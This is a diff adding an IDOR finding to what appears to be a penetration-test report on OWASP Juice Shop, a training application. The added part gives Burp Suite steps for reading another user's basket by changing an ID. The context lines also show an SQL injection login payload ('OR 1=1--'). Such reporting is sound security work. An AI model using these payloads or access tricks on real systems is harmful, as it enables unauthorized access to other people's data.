@@ -46,3 +46,43 @@ The user authentication endpoint fails to properly sanitize user-supplied input 
      "email": "' OR 1=1--",
      "password": "password123"
    }
+   ---
+
+### VULN-02: Insecure Direct Object Reference (IDOR) — Unauthorized Basket Access
+
+* **Severity:** **HIGH** (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N — **7.5**)
+* **OWASP Category:** A01:2021 – Broken Access Control
+* **Vulnerable Endpoint:** `GET /rest/basket/{basketId}`
+* **Vulnerable Parameter:** `{basketId}` (URL Path Segment)
+
+#### Description
+The application relies on user-supplied integer identifiers to retrieve shopping basket details. It fails to enforce server-side access control checks to verify whether the authenticated user requesting the resource actually owns the target `basketId`. Consequently, an authenticated attacker can access sensitive cart information and transaction items belonging to other users.
+
+#### Steps to Reproduce
+1. Log in to OWASP Juice Shop as a standard user (`User A`).
+2. Add any item to the shopping cart and navigate to the cart page (`/#/basket`).
+3. Intercept the outbound HTTP request using **Burp Suite Proxy**:
+   ```http
+   GET /rest/basket/1 HTTP/1.1
+   Host: localhost:3000
+   Authorization: Bearer <User_A_JWT_Token>
+Send the request to Burp Repeater and modify the path parameter from /rest/basket/1 to /rest/basket/2.
+Observe the server response returning an HTTP 200 OK status containing the item list and pricing details for User B's shopping cart.
+Proof of Concept (PoC)
+// Request: GET /rest/basket/2
+// Response: 200 OK
+{
+  "status": "success",
+  "data": {
+    "id": 2,
+    "UserId": 2,
+    "Products": [
+      {
+        "id": 1,
+        "name": "Apple Juice (1000ml)",
+        "price": 1.99,
+        "BasketItem": { "quantity": 3 }
+      }
+    ]
+  }
+}
